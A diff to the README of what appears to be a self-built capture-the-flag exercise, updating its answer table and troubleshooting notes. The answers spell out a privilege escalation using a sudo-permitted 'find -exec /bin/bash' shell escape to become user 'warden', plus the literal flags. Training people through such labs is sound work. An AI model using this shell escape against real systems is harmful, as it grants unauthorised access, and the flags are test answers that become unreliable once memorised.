@@ -59,7 +59,7 @@ To change the post-it password, edit `PASS` at the top of `setup.sh` and re-run.
 | # | Flag | How |
 |---|------|-----|
 | 1 | `FLAG{dotfiles_hide_things}` | `ls -a`, then `cat .not_here` |
-| 2 | `FLAG{sudo_find_is_a_shell}` | `sudo -l` shows `find` runnable as `warden`. Run `sudo -u warden find . -exec /bin/bash \;`, then `cat /home/warden/flag2.txt` |
+| 2 | `FLAG{sudo_find_is_a_shell}` | `sudo -l` shows `find` runnable as `warden`. Run `sudo -u warden find . -exec /bin/bash \;` (or `find /home/warden -maxdepth 0 ...` if the current directory is not readable by warden — it spawns one shell), then `cat /home/warden/flag2.txt` |
 | 3 | `FLAG{history_never_forgets}` | As `warden`: `cat ~/.bash_history` points at `.vault`, then `cat ~/.vault` |
 
 Submit with `flag FLAG{...}`. Flags are stored only as SHA-256 hashes in
@@ -81,4 +81,8 @@ Submit with `flag FLAG{...}`. Flags are stored only as SHA-256 hashes in
   `gnome-terminal`, `xfce4-terminal`, `mate-terminal` or `xterm`.
 - **Boxes instead of characters in the rain:** the font lacks katakana. Edit the
   `chars=` line in `intro.sh`.
+- **`sudo -u warden find .` gives "Permission denied" on `.`:** guest's home is
+  mode 700, so warden cannot read it and no `-exec` ever fires. As root run
+  `chmod 755 /home/guest`, or play the trick from a readable directory:
+  `sudo -u warden find /home/warden -maxdepth 0 -exec /bin/bash \;`.
 - **Test the intro without installing:** `./intro.sh banner.txt`
